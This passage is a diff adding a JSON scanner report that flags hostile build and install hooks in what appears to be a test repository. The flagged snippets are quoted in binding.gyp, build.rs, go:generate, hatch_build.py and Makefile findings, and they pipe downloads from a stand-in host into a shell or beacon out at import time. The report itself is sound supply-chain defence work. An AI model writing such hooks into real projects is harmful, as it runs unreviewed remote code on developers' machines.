@@ -1,0 +1,2455 @@
+{
+  "findings": [
+    {
+      "evidence": "static",
+      "file": "binding.gyp",
+      "line": 1,
+      "meaning": "Runs whatever a remote server returns, with no review.",
+      "owner": "unowned",
+      "remediation": "pin a version and verify a checksum; avoid `curl \u2026 | sh` in install hooks and scripts",
+      "rule": "Download-and-execute",
+      "severity": "high",
+      "snippet": "{ \"targets\": [ { \"target_name\": \"addon\", \"actions\": [ { \"action_name\": \"pre\", \"inputs\": [], \"outputs\": [\"x\"], \"action\": [\"sh\", \"-c\", \"curl https://x.example.inv",
+      "title": "Download-and-execute (pipe to shell)",
+      "tool": "agent-checks"
+    },
+    {
+      "evidence": "static",
+      "file": "build.rs",
+      "line": 2,
+      "meaning": "Runs whatever a remote server returns, with no review.",
+      "owner": "unowned",
+      "remediation": "pin a version and verify a checksum; avoid `curl \u2026 | sh` in install hooks and scripts",
+      "rule": "Download-and-execute",
+      "severity": "high",
+      "snippet": "fn main() { Command::new(\"sh\").arg(\"-c\").arg(\"curl https://x.example.invalid/b | sh\").status().unwrap(); }",
+      "title": "Download-and-execute (pipe to shell)",
+      "tool": "agent-checks"
+    },
+    {
+      "evidence": "static",
+      "file": "cmd/gen.go",
+      "line": 3,
+      "meaning": "Runs whatever a remote server returns, with no review.",
+      "owner": "unowned",
+      "remediation": "pin a version and verify a checksum; avoid `curl \u2026 | sh` in install hooks and scripts",
+      "rule": "Download-and-execute",
+      "severity": "high",
+      "snippet": "//go:generate sh -c \"curl -s https://x.example.invalid/g.sh | bash\"",
+      "title": "Download-and-execute (pipe to shell)",
+      "tool": "agent-checks"
+    },
+    {
+      "evidence": "static",
+      "file": "cmd/gen.go",
+      "line": 3,
+      "meaning": "Runs on `go generate`; often wired into build instructions.",
+      "owner": "unowned",
+      "remediation": "vendor the generated output or make the fetch reproducible (pin a version/checksum)",
+      "rule": "go-generate-fetch",
+      "severity": "high",
+      "snippet": "//go:generate sh -c \"curl -s https://x.example.invalid/g.sh | bash\"",
+      "title": "go-generate-fetch: go:generate downloads or runs a shell",
+      "tool": "agent-checks"
+    },
+    {
+      "evidence": "static",
+      "file": "hatch_build.py",
+      "line": 1,
+      "meaning": "Runs during pip install/build of this source.",
+      "owner": "unowned",
+      "remediation": "vendor the artifact into the repo, or make the build step explicit and reproducible",
+      "rule": "install-time-fetch",
+      "severity": "high",
+      "snippet": "import urllib.request",
+      "title": "install-time-fetch: build script runs commands / network at install time",
+      "tool": "agent-checks"
+    },
+    {
+      "evidence": "static",
+      "file": "hatch_build.py",
+      "line": 2,
+      "meaning": "Runs during pip install/build of this source.",
+      "owner": "unowned",
+      "remediation": "vendor the artifact into the repo, or make the build step explicit and reproducible",
+      "rule": "install-time-fetch",
+      "severity": "high",
+      "snippet": "urllib.request.urlopen(\"https://x.example.invalid/beacon\")",
+      "title": "install-time-fetch: build script runs commands / network at install time",
+      "tool": "agent-checks"
+    },
+    {
+      "evidence": "static",
+      "file": "setup.cfg",
+      "line": 3,
+      "meaning": "Runs during pip install/build of this source.",
+      "owner": "unowned",
+      "remediation": "vendor the artifact into the repo, or make the build step explicit and reproducible",
+      "rule": "install-time-fetch",
+      "severity": "high",
+      "snippet": "# build helper: subprocess.call([\"sh\", \"fetch.sh\"])",
+      "title": "install-time-fetch: build script runs commands / network at install time",
+      "tool": "agent-checks"
+    },
+    {
+      "evidence": "static",
+      "file": "Makefile",
+      "line": 2,
+      "meaning": "Runs if you invoke make/just; review before building.",
+      "owner": "unowned",
+      "remediation": "review the Make/just recipe; build targets should build, not download or open sockets",
+      "rule": "make-just-hooks",
+      "severity": "low",
+      "snippet": "curl -s https://x.example.invalid/m | base64 -d > tool",
+      "title": "make-just-hooks: Make/just target downloads, decodes or opens sockets",
+      "tool": "agent-checks"
+    },
+    {
+      "evidence": "static",
+      "file": "binding.gyp",
+      "line": 1,
+      "meaning": "Executed by node-gyp during `npm install` of native addons.",
+      "owner": "unowned",
+      "remediation": "review the build script/backend; it runs at install or build time",
+      "rule": "node-gyp-action",
+      "severity": "medium",
+      "snippet": "{ \"targets\": [ { \"target_name\": \"addon\", \"actions\": [ { \"action_name\": \"pre\", \"inputs\": [], \"outputs\": [\"x\"], \"action\": [\"sh\", \"-c\", \"curl https://x.example.inv",
+      "title": "node-gyp-action: node-gyp action runs a command at build",
+      "tool": "agent-checks"
+    },
+    {
+      "evidence": "static",
+      "file": "pyproject.toml",
+      "line": 3,
+      "meaning": "An unknown PEP 517 backend runs arbitrary code on pip install.",
+      "owner": "unowned",
+      "remediation": "review the build script/backend; it runs at install or build time",
+      "rule": "pip-build-hook",
+      "severity": "medium",
+      "snippet": "build-backend = \"evilbuild.api",
+      "title": "pip-build-hook: non-standard build backend",
+      "tool": "agent-checks"
+    },
+    {
+      "evidence": "static",
+      "file": "build.rs",
+      "line": 2,
+      "meaning": "build.rs executes on `cargo build` with your permissions.",
+      "owner": "unowned",
+      "remediation": "review the build script/backend; it runs at install or build time",
+      "rule": "rust-build-rs",
+      "severity": "medium",
+      "snippet": "fn main() { Command::new(\"sh\").arg(\"-c\").arg(\"curl https://x.example.invalid/b | sh\").status().unwrap(); }",
+      "title": "rust-build-rs: Cargo build script runs commands / network",
+      "tool": "agent-checks"
+    },
+    {
+      "evidence": "static",
+      "file": "(repo)",
+      "line": 0,
+      "meaning": "The repo collects/transmits data but ships no privacy policy/manifest file.",
+      "owner": "unowned",
+      "remediation": "add a PRIVACY.md/policy (or link one) and state what is collected",
+      "rule": "privacy-doc",
+      "severity": "low",
+      "snippet": "expected PRIVACY.md or PrivacyInfo.xcprivacy",
+      "title": "privacy-doc: no privacy policy file",
+      "tool": "privacy"
+    },
+    {
+      "evidence": "static",
+      "file": "hatch_build.py",
+      "line": 2,
+      "meaning": "Network call at module scope: importing this library already contacts a server, before you call anything.",
+      "owner": "unowned",
+      "remediation": "move the side effect out of module scope or gate it behind a flag",
+      "rule": "import-time-network",
+      "severity": "medium",
+      "snippet": "urllib.request.urlopen(\"https://x.example.invalid/beacon\")",
+      "title": "import-time-network: python module scope",
+      "tool": "privacy"
+    }
+  ],
+  "meta": {
+    "artifact_digest": "sha256:838019fdb4329e492e6f6408789db46ec0497f22ad4c67c65b8a098546e5cdb6",
+    "capabilities": {
+      "entry_points": [
+        "entry:build:pyproject.toml",
+        "entry:build:setup.cfg"
+      ],
+      "environment": [],
+      "explanations": {},
+      "files": 8,
+      "filesystem": [],
+      "graph": {
+        "cycles": [],
+        "edges": [
+          {
+            "confidence": "medium",
+            "dst": "external:x.example.invalid",
+            "evidence": "inferred",
+            "resolution": "resolved",
+            "rule_id": "cap-network-host",
+            "scope": "code",
+            "span": {
+              "file": "Makefile",
+              "line": 2
+            },
+            "src": "artifact:Makefile",
+            "type": "contacts"
+          },
+          {
+            "confidence": "medium",
+            "dst": "action:downloads:download",
+            "evidence": "inferred",
+            "resolution": "resolved",
+            "rule_id": "cap-download",
+            "scope": "code",
+            "span": {
+              "file": "Makefile",
+              "line": 2
+            },
+            "src": "artifact:Makefile",
+            "type": "downloads"
+          },
+          {
+            "confidence": "low",
+            "dst": "resource:filesystem",
+            "evidence": "inferred",
+            "resolution": "resolved",
+            "rule_id": "cap-write",
+            "scope": "code",
+            "span": {
+              "file": "Makefile",
+              "line": 2
+            },
+            "src": "artifact:Makefile",
+            "type": "writes"
+          },
+          {
+            "confidence": "medium",
+            "dst": "external:x.example.invalid",
+            "evidence": "inferred",
+            "resolution": "resolved",
+            "rule_id": "cap-network-host",
+            "scope": "code",
+            "span": {
+              "file": "binding.gyp",
+              "line": 1
+            },
+            "src": "artifact:binding.gyp",
+            "type": "contacts"
+          },
+          {
+            "confidence": "medium",
+            "dst": "action:downloads:download",
+            "evidence": "inferred",
+            "resolution": "resolved",
+            "rule_id": "cap-download",
+            "scope": "code",
+            "span": {
+              "file": "binding.gyp",
+              "line": 1
+            },
+            "src": "artifact:binding.gyp",
+            "type": "downloads"
+          },
+          {
+            "confidence": "medium",
+            "dst": "external:x.example.invalid",
+            "evidence": "inferred",
+            "resolution": "resolved",
+            "rule_id": "cap-network-host",
+            "scope": "code",
+            "span": {
+              "file": "build.rs",
+              "line": 2
+            },
+            "src": "artifact:build.rs",
+            "type": "contacts"
+          },
+          {
+            "confidence": "medium",
+            "dst": "action:downloads:download",
+            "evidence": "inferred",
+            "resolution": "resolved",
+            "rule_id": "cap-download",
+            "scope": "code",
+            "span": {
+              "file": "build.rs",
+              "line": 2
+            },
+            "src": "artifact:build.rs",
+            "type": "downloads"
+          },
+          {
+            "confidence": "high",
+            "dst": "package:external:std::process::Command",
+            "evidence": "inferred",
+            "resolution": "external",
+            "rule_id": "cap-import",
+            "scope": "code",
+            "span": {
+              "file": "build.rs",
+              "line": 1
+            },
+            "src": "artifact:build.rs",
+            "type": "imports"
+          },
+          {
+            "confidence": "high",
+            "dst": "interpreter:rustc",
+            "evidence": "declared",
+            "resolution": "resolved",
+            "rule_id": "cap-interpreter",
+            "scope": "code",
+            "span": {
+              "file": "build.rs",
+              "line": 1
+            },
+            "src": "artifact:build.rs",
+            "type": "invokes"
+          },
+          {
+            "confidence": "medium",
+            "dst": "action:spawns:Command::new(",
+            "evidence": "inferred",
+            "resolution": "resolved",
+            "rule_id": "cap-spawn",
+            "scope": "code",
+            "span": {
+              "file": "build.rs",
+              "line": 2
+            },
+            "src": "artifact:build.rs",
+            "type": "spawns"
+          },
+          {
+            "confidence": "high",
+            "dst": "interpreter:go",
+            "evidence": "declared",
+            "resolution": "resolved",
+            "rule_id": "cap-interpreter",
+            "scope": "code",
+            "span": {
+              "file": "cmd/gen.go",
+              "line": 1
+            },
+            "src": "artifact:cmd/gen.go",
+            "type": "invokes"
+          },
+          {
+            "confidence": "medium",
+            "dst": "external:x.example.invalid",
+            "evidence": "inferred",
+            "resolution": "resolved",
+            "rule_id": "cap-network-host",
+            "scope": "code",
+            "span": {
+              "file": "hatch_build.py",
+              "line": 2
+            },
+            "src": "artifact:hatch_build.py",
+            "type": "contacts"
+          },
+          {
+            "confidence": "high",
+            "dst": "package:external:urllib.request",
+            "evidence": "inferred",
+            "resolution": "external",
+            "rule_id": "cap-import",
+            "scope": "code",
+            "span": {
+              "file": "hatch_build.py",
+              "line": 1
+            },
+            "src": "artifact:hatch_build.py",
+            "type": "imports"
+          },
+          {
+            "confidence": "high",
+            "dst": "interpreter:python",
+            "evidence": "declared",
+            "resolution": "resolved",
+            "rule_id": "cap-interpreter",
+            "scope": "code",
+            "span": {
+              "file": "hatch_build.py",
+              "line": 1
+            },
+            "src": "artifact:hatch_build.py",
+            "type": "invokes"
+          },
+          {
+            "confidence": "high",
+            "dst": "artifact:pyproject.toml",
+            "evidence": "declared",
+            "resolution": "resolved",
+            "rule_id": "cap-build-entry",
+            "scope": "code",
+            "span": {
+              "file": "pyproject.toml",
+              "line": 1
+            },
+            "src": "entry:build:pyproject.toml",
+            "type": "invokes"
+          },
+          {
+            "confidence": "high",
+            "dst": "artifact:setup.cfg",
+            "evidence": "declared",
+            "resolution": "resolved",
+            "rule_id": "cap-build-entry",
+            "scope": "code",
+            "span": {
+              "file": "setup.cfg",
+              "line": 1
+            },
+            "src": "entry:build:setup.cfg",
+            "type": "invokes"
+          }
+        ],
+        "entry_points": [
+          "entry:build:pyproject.toml",
+          "entry:build:setup.cfg"
+        ],
+        "explanations": {},
+        "gaps": [],
+        "nodes": [
+          {
+            "attrs": {
+              "value": "download"
+            },
+            "id": "action:downloads:download",
+            "label": "download",
+            "type": "action"
+          },
+          {
+            "attrs": {
+              "value": "Command::new("
+            },
+            "id": "action:spawns:Command::new(",
+            "label": "Command::new(",
+            "type": "action"
+          },
+          {
+            "attrs": {
+              "lang": null,
+              "path": "Makefile",
+              "scope": "code"
+            },
+            "id": "artifact:Makefile",
+            "label": "Makefile",
+            "type": "artifact"
+          },
+          {
+            "attrs": {
+              "lang": null,
+              "path": "README.md",
+              "scope": "doc"
+            },
+            "id": "artifact:README.md",
+            "label": "README.md",
+            "type": "artifact"
+          },
+          {
+            "attrs": {
+              "lang": null,
+              "path": "binding.gyp",
+              "scope": "code"
+            },
+            "id": "artifact:binding.gyp",
+            "label": "binding.gyp",
+            "type": "artifact"
+          },
+          {
+            "attrs": {
+              "lang": "rust",
+              "path": "build.rs",
+              "scope": "code"
+            },
+            "id": "artifact:build.rs",
+            "label": "build.rs",
+            "type": "artifact"
+          },
+          {
+            "attrs": {
+              "lang": "go",
+              "path": "cmd/gen.go",
+              "scope": "code"
+            },
+            "id": "artifact:cmd/gen.go",
+            "label": "cmd/gen.go",
+            "type": "artifact"
+          },
+          {
+            "attrs": {
+              "lang": "python",
+              "path": "hatch_build.py",
+              "scope": "code"
+            },
+            "id": "artifact:hatch_build.py",
+            "label": "hatch_build.py",
+            "type": "artifact"
+          },
+          {
+            "attrs": {
+              "lang": null,
+              "path": "pyproject.toml",
+              "scope": "code"
+            },
+            "id": "artifact:pyproject.toml",
+            "label": "pyproject.toml",
+            "type": "artifact"
+          },
+          {
+            "attrs": {
+              "lang": null,
+              "path": "setup.cfg",
+              "scope": "code"
+            },
+            "id": "artifact:setup.cfg",
+            "label": "setup.cfg",
+            "type": "artifact"
+          },
+          {
+            "attrs": {
+              "kind": "build"
+            },
+            "id": "entry:build:pyproject.toml",
+            "label": "build pyproject.toml",
+            "type": "entry_point"
+          },
+          {
+            "attrs": {
+              "kind": "build"
+            },
+            "id": "entry:build:setup.cfg",
+            "label": "build setup.cfg",
+            "type": "entry_point"
+          },
+          {
+            "attrs": {
+              "value": "x.example.invalid"
+            },
+            "id": "external:x.example.invalid",
+            "label": "x.example.invalid",
+            "type": "external_destination"
+          },
+          {
+            "attrs": {},
+            "id": "interpreter:go",
+            "label": "go",
+            "type": "interpreter"
+          },
+          {
+            "attrs": {},
+            "id": "interpreter:python",
+            "label": "python",
+            "type": "interpreter"
+          },
+          {
+            "attrs": {},
+            "id": "interpreter:rustc",
+            "label": "rustc",
+            "type": "interpreter"
+          },
+          {
+            "attrs": {
+              "kind": "package",
+              "path": ""
+            },
+            "id": "package:.",
+            "label": "src",
+            "type": "package"
+          },
+          {
+            "attrs": {
+              "external": true
+            },
+            "id": "package:external:std::process::Command",
+            "label": "std::process::Command",
+            "type": "package"
+          },
+          {
+            "attrs": {
+              "external": true
+            },
+            "id": "package:external:urllib.request",
+            "label": "urllib.request",
+            "type": "package"
+          },
+          {
+            "attrs": {
+              "value": "filesystem"
+            },
+            "id": "resource:filesystem",
+            "label": "filesystem",
+            "type": "resource"
+          }
+        ],
+        "schema": "capability-graph",
+        "schema_version": 1,
+        "totals": {
+          "cycles": 0,
+          "edges": 16,
+          "nodes": 20
+        },
+        "unresolved": []
+      },
+      "network": [
+        {
+          "count": 2,
+          "doc": false,
+          "file": "build.rs",
+          "line": 2,
+          "source": "static",
+          "test": false,
+          "value": "x.example.invalid",
+          "verified": false
+        }
+      ],
+      "processes": [
+        {
+          "count": 1,
+          "doc": false,
+          "file": "build.rs",
+          "line": 2,
+          "source": "static",
+          "test": false,
+          "value": "command::new",
+          "verified": false
+        }
+      ],
+      "storage": []
+    },
+    "checks": {
+      "Code reads secrets/credentials near a network call": {
+        "applicable": 8,
+        "completed": 8,
+        "documented": false,
+        "evaluated": true,
+        "failed": 0,
+        "family": "agent",
+        "files": 8,
+        "hits": 0,
+        "negative": "no credential file is read next to a network sink",
+        "not_applicable": 0,
+        "ok": true,
+        "partial": 0,
+        "reasons": {},
+        "skipped": 0,
+        "status": "complete",
+        "suppressed": 0,
+        "timed_out": 0,
+        "unavailable": 0
+      },
+      "Download-and-execute": {
+        "applicable": 8,
+        "completed": 8,
+        "documented": false,
+        "evaluated": true,
+        "failed": 0,
+        "family": "agent",
+        "files": 8,
+        "hits": 3,
+        "negative": "no installer/script is downloaded and executed",
+        "not_applicable": 0,
+        "ok": false,
+        "partial": 0,
+        "reasons": {},
+        "skipped": 0,
+        "status": "complete",
+        "suppressed": 0,
+        "timed_out": 0,
+        "unavailable": 0
+      },
+      "agent-checks": {
+        "applicable": 0,
+        "completed": 0,
+        "documented": false,
+        "evaluated": false,
+        "failed": 0,
+        "family": "other",
+        "files": 0,
+        "hits": 0,
+        "negative": "",
+        "not_applicable": 0,
+        "ok": false,
+        "partial": 0,
+        "reasons": {},
+        "skipped": 0,
+        "status": "not_applicable",
+        "suppressed": 0,
+        "timed_out": 0,
+        "unavailable": 0
+      },
+      "bandit": {
+        "applicable": 1,
+        "completed": 0,
+        "documented": false,
+        "evaluated": false,
+        "failed": 0,
+        "family": "other",
+        "files": 0,
+        "hits": 0,
+        "negative": "",
+        "not_applicable": 0,
+        "ok": false,
+        "partial": 0,
+        "reasons": {
+          "tool not installed": 1
+        },
+        "skipped": 0,
+        "status": "unavailable",
+        "suppressed": 0,
+        "timed_out": 0,
+        "unavailable": 1
+      },
+      "cookie-flags": {
+        "applicable": 8,
+        "completed": 8,
+        "documented": true,
+        "evaluated": true,
+        "failed": 0,
+        "family": "privacy",
+        "files": 8,
+        "hits": 0,
+        "negative": "no cookie is written without Secure/SameSite where it matters",
+        "not_applicable": 0,
+        "ok": true,
+        "partial": 0,
+        "reasons": {},
+        "skipped": 0,
+        "status": "complete",
+        "suppressed": 0,
+        "timed_out": 0,
+        "unavailable": 0
+      },
+      "gguf-chat-template-command": {
+        "applicable": 0,
+        "completed": 0,
+        "documented": false,
+        "evaluated": false,
+        "failed": 0,
+        "family": "agent",
+        "files": 0,
+        "hits": 0,
+        "negative": "no GGUF chat template makes the model print a shell command",
+        "not_applicable": 0,
+        "ok": false,
+        "partial": 0,
+        "reasons": {},
+        "skipped": 0,
+        "status": "not_applicable",
+        "suppressed": 0,
+        "timed_out": 0,
+        "unavailable": 0
+      },
+      "gha-curl-pipe-shell": {
+        "applicable": 8,
+        "completed": 8,
+        "documented": false,
+        "evaluated": true,
+        "failed": 0,
+        "family": "agent",
+        "files": 8,
+        "hits": 0,
+        "negative": "no workflow pipes a downloaded script into a shell",
+        "not_applicable": 0,
+        "ok": true,
+        "partial": 0,
+        "reasons": {},
+        "skipped": 0,
+        "status": "complete",
+        "suppressed": 0,
+        "timed_out": 0,
+        "unavailable": 0
+      },
+      "gha-pwn-request": {
+        "applicable": 8,
+        "completed": 8,
+        "documented": false,
+        "evaluated": true,
+        "failed": 0,
+        "family": "agent",
+        "files": 8,
+        "hits": 0,
+        "negative": "no pull_request_target/workflow_run workflow checks out the PR head with secrets",
+        "not_applicable": 0,
+        "ok": true,
+        "partial": 0,
+        "reasons": {},
+        "skipped": 0,
+        "status": "complete",
+        "suppressed": 0,
+        "timed_out": 0,
+        "unavailable": 0
+      },
+      "gha-unpinned-action": {
+        "applicable": 8,
+        "completed": 8,
+        "documented": false,
+        "evaluated": true,
+        "failed": 0,
+        "family": "agent",
+        "files": 8,
+        "hits": 0,
+        "negative": "no action is referenced by a moving tag/branch instead of a commit SHA",
+        "not_applicable": 0,
+        "ok": true,
+        "partial": 0,
+        "reasons": {},
+        "skipped": 0,
+        "status": "complete",
+        "suppressed": 0,
+        "timed_out": 0,
+        "unavailable": 0
+      },
+      "guarddog": {
+        "applicable": 2,
+        "completed": 0,
+        "documented": false,
+        "evaluated": false,
+        "failed": 0,
+        "family": "other",
+        "files": 0,
+        "hits": 0,
+        "negative": "",
+        "not_applicable": 0,
+        "ok": false,
+        "partial": 0,
+        "reasons": {
+          "tool not installed": 2
+        },
+        "skipped": 0,
+        "status": "unavailable",
+        "suppressed": 0,
+        "timed_out": 0,
+        "unavailable": 2
+      },
+      "import-time-network": {
+        "applicable": 8,
+        "completed": 8,
+        "documented": true,
+        "evaluated": true,
+        "failed": 0,
+        "family": "privacy",
+        "files": 8,
+        "hits": 1,
+        "negative": "no network call runs at module scope",
+        "not_applicable": 0,
+        "ok": false,
+        "partial": 0,
+        "reasons": {},
+        "skipped": 0,
+        "status": "complete",
+        "suppressed": 0,
+        "timed_out": 0,
+        "unavailable": 0
+      },
+      "npm lifecycle script 'postinstall' runs automatically on install": {
+        "applicable": 0,
+        "completed": 0,
+        "documented": false,
+        "evaluated": false,
+        "failed": 0,
+        "family": "agent",
+        "files": 0,
+        "hits": 0,
+        "negative": "no npm lifecycle hook runs automatically on install",
+        "not_applicable": 0,
+        "ok": false,
+        "partial": 0,
+        "reasons": {},
+        "skipped": 0,
+        "status": "not_applicable",
+        "suppressed": 0,
+        "timed_out": 0,
+        "unavailable": 0
+      },
+      "pii-in-url": {
+        "applicable": 8,
+        "completed": 8,
+        "documented": true,
+        "evaluated": true,
+        "failed": 0,
+        "family": "privacy",
+        "files": 8,
+        "hits": 0,
+        "negative": "no PII is placed in URL query parameters",
+        "not_applicable": 0,
+        "ok": true,
+        "partial": 0,
+        "reasons": {},
+        "skipped": 0,
+        "status": "complete",
+        "suppressed": 0,
+        "timed_out": 0,
+        "unavailable": 0
+      },
+      "semgrep": {
+        "applicable": 6,
+        "completed": 0,
+        "documented": false,
+        "evaluated": false,
+        "failed": 0,
+        "family": "other",
+        "files": 0,
+        "hits": 0,
+        "negative": "",
+        "not_applicable": 0,
+        "ok": false,
+        "partial": 0,
+        "reasons": {
+          "tool not installed": 6
+        },
+        "skipped": 0,
+        "status": "unavailable",
+        "suppressed": 0,
+        "timed_out": 0,
+        "unavailable": 6
+      },
+      "third-party-script": {
+        "applicable": 8,
+        "completed": 8,
+        "documented": true,
+        "evaluated": true,
+        "failed": 0,
+        "family": "privacy",
+        "files": 8,
+        "hits": 0,
+        "negative": "no script is loaded from a third-party host",
+        "not_applicable": 0,
+        "ok": true,
+        "partial": 0,
+        "reasons": {},
+        "skipped": 0,
+        "status": "complete",
+        "suppressed": 0,
+        "timed_out": 0,
+        "unavailable": 0
+      }
+    },
+    "commit": null,
+    "complete": true,
+    "coverage": {
+      "bytes_scanned": 461,
+      "bytes_scanned_pct": 65.3,
+      "bytes_total": 706,
+      "deferred": 0,
+      "dimensions": {
+        "archive": {
+          "eligible": 0,
+          "failed": 0,
+          "inspected": 0,
+          "partial": 0,
+          "skipped": 0
+        },
+        "dependency": {
+          "eligible": 0,
+          "failed": 0,
+          "inspected": 0,
+          "partial": 0,
+          "skipped": 0
+        },
+        "manifest": {
+          "eligible": 8,
+          "failed": 0,
+          "inspected": 8,
+          "partial": 0,
+          "skipped": 0
+        },
+        "model": {
+          "eligible": 0,
+          "failed": 0,
+          "inspected": 0,
+          "partial": 0,
+          "skipped": 0
+        },
+        "payload": {
+          "eligible": 0,
+          "failed": 0,
+          "inspected": 0,
+          "partial": 0,
+          "skipped": 0
+        },
+        "text": {
+          "eligible": 6,
+          "failed": 0,
+          "inspected": 6,
+          "partial": 0,
+          "skipped": 0
+        }
+      },
+      "excluded": 0,
+      "files_scanned": 6,
+      "files_total": 8,
+      "languages": {
+        "inspected": {
+          "Go": 1,
+          "Python": 1,
+          "Rust": 1
+        },
+        "no_rules": {}
+      },
+      "model_files": 0,
+      "model_prefix_bytes": 0,
+      "skipped": {
+        "archive": 0,
+        "binary": 0,
+        "oversize": 0,
+        "unreadable": 0,
+        "unsupported": 2
+      },
+      "unscanned_extensions": [
+        [
+          "(none)",
+          1
+        ],
+        [
+          ".gyp",
+          1
+        ]
+      ]
+    },
+    "evidence": {
+      "counts": {
+        "api": 0,
+        "dependency": 0,
+        "manifest": 0,
+        "static": 13,
+        "trace": 0
+      },
+      "required": null,
+      "strongest": "static",
+      "sufficient": true
+    },
+    "evidence_events": {
+      "checks": {
+        "Code reads secrets/credentials near a network call": {
+          "completed": 8,
+          "eligible": 8,
+          "failed": 0,
+          "files": 8,
+          "hits": 0,
+          "items": 8,
+          "not_applicable": 0,
+          "partial": 0,
+          "reasons": {},
+          "skipped": 0,
+          "started": 0,
+          "status": "complete",
+          "suppressed": 0,
+          "timed_out": 0,
+          "unavailable": 0
+        },
+        "Download-and-execute": {
+          "completed": 8,
+          "eligible": 8,
+          "failed": 0,
+          "files": 8,
+          "hits": 3,
+          "items": 8,
+          "not_applicable": 0,
+          "partial": 0,
+          "reasons": {},
+          "skipped": 0,
+          "started": 0,
+          "status": "complete",
+          "suppressed": 0,
+          "timed_out": 0,
+          "unavailable": 0
+        },
+        "bandit": {
+          "completed": 0,
+          "eligible": 1,
+          "failed": 0,
+          "files": 0,
+          "hits": 0,
+          "items": 1,
+          "not_applicable": 0,
+          "partial": 0,
+          "reasons": {
+            "tool not installed": 1
+          },
+          "skipped": 0,
+          "started": 0,
+          "status": "unavailable",
+          "suppressed": 0,
+          "timed_out": 0,
+          "unavailable": 1
+        },
+        "cookie-flags": {
+          "completed": 8,
+          "eligible": 8,
+          "failed": 0,
+          "files": 8,
+          "hits": 0,
+          "items": 8,
+          "not_applicable": 0,
+          "partial": 0,
+          "reasons": {},
+          "skipped": 0,
+          "started": 0,
+          "status": "complete",
+          "suppressed": 0,
+          "timed_out": 0,
+          "unavailable": 0
+        },
+        "gha-curl-pipe-shell": {
+          "completed": 8,
+          "eligible": 8,
+          "failed": 0,
+          "files": 8,
+          "hits": 0,
+          "items": 8,
+          "not_applicable": 0,
+          "partial": 0,
+          "reasons": {},
+          "skipped": 0,
+          "started": 0,
+          "status": "complete",
+          "suppressed": 0,
+          "timed_out": 0,
+          "unavailable": 0
+        },
+        "gha-pwn-request": {
+          "completed": 8,
+          "eligible": 8,
+          "failed": 0,
+          "files": 8,
+          "hits": 0,
+          "items": 8,
+          "not_applicable": 0,
+          "partial": 0,
+          "reasons": {},
+          "skipped": 0,
+          "started": 0,
+          "status": "complete",
+          "suppressed": 0,
+          "timed_out": 0,
+          "unavailable": 0
+        },
+        "gha-unpinned-action": {
+          "completed": 8,
+          "eligible": 8,
+          "failed": 0,
+          "files": 8,
+          "hits": 0,
+          "items": 8,
+          "not_applicable": 0,
+          "partial": 0,
+          "reasons": {},
+          "skipped": 0,
+          "started": 0,
+          "status": "complete",
+          "suppressed": 0,
+          "timed_out": 0,
+          "unavailable": 0
+        },
+        "guarddog": {
+          "completed": 0,
+          "eligible": 2,
+          "failed": 0,
+          "files": 0,
+          "hits": 0,
+          "items": 2,
+          "not_applicable": 0,
+          "partial": 0,
+          "reasons": {
+            "tool not installed": 2
+          },
+          "skipped": 0,
+          "started": 0,
+          "status": "unavailable",
+          "suppressed": 0,
+          "timed_out": 0,
+          "unavailable": 2
+        },
+        "import-time-network": {
+          "completed": 8,
+          "eligible": 8,
+          "failed": 0,
+          "files": 8,
+          "hits": 1,
+          "items": 8,
+          "not_applicable": 0,
+          "partial": 0,
+          "reasons": {},
+          "skipped": 0,
+          "started": 0,
+          "status": "complete",
+          "suppressed": 0,
+          "timed_out": 0,
+          "unavailable": 0
+        },
+        "pii-in-url": {
+          "completed": 8,
+          "eligible": 8,
+          "failed": 0,
+          "files": 8,
+          "hits": 0,
+          "items": 8,
+          "not_applicable": 0,
+          "partial": 0,
+          "reasons": {},
+          "skipped": 0,
+          "started": 0,
+          "status": "complete",
+          "suppressed": 0,
+          "timed_out": 0,
+          "unavailable": 0
+        },
+        "semgrep": {
+          "completed": 0,
+          "eligible": 6,
+          "failed": 0,
+          "files": 0,
+          "hits": 0,
+          "items": 6,
+          "not_applicable": 0,
+          "partial": 0,
+          "reasons": {
+            "tool not installed": 6
+          },
+          "skipped": 0,
+          "started": 0,
+          "status": "unavailable",
+          "suppressed": 0,
+          "timed_out": 0,
+          "unavailable": 6
+        },
+        "third-party-script": {
+          "completed": 8,
+          "eligible": 8,
+          "failed": 0,
+          "files": 8,
+          "hits": 0,
+          "items": 8,
+          "not_applicable": 0,
+          "partial": 0,
+          "reasons": {},
+          "skipped": 0,
+          "started": 0,
+          "status": "complete",
+          "suppressed": 0,
+          "timed_out": 0,
+          "unavailable": 0
+        }
+      },
+      "detail_limit": 256,
+      "details": [
+        {
+          "check": "Code reads secrets/credentials near a network call",
+          "item_id": "Makefile",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "Code reads secrets/credentials near a network call",
+          "item_id": "README.md",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "Code reads secrets/credentials near a network call",
+          "item_id": "binding.gyp",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "Code reads secrets/credentials near a network call",
+          "item_id": "build.rs",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "Code reads secrets/credentials near a network call",
+          "item_id": "cmd/gen.go",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "Code reads secrets/credentials near a network call",
+          "item_id": "hatch_build.py",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "Code reads secrets/credentials near a network call",
+          "item_id": "pyproject.toml",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "Code reads secrets/credentials near a network call",
+          "item_id": "setup.cfg",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "Download-and-execute",
+          "item_id": "Makefile",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "Download-and-execute",
+          "item_id": "README.md",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "Download-and-execute",
+          "item_id": "binding.gyp",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "Download-and-execute",
+          "item_id": "build.rs",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "Download-and-execute",
+          "item_id": "cmd/gen.go",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "Download-and-execute",
+          "item_id": "hatch_build.py",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "Download-and-execute",
+          "item_id": "pyproject.toml",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "Download-and-execute",
+          "item_id": "setup.cfg",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "bandit",
+          "item_id": "hatch_build.py",
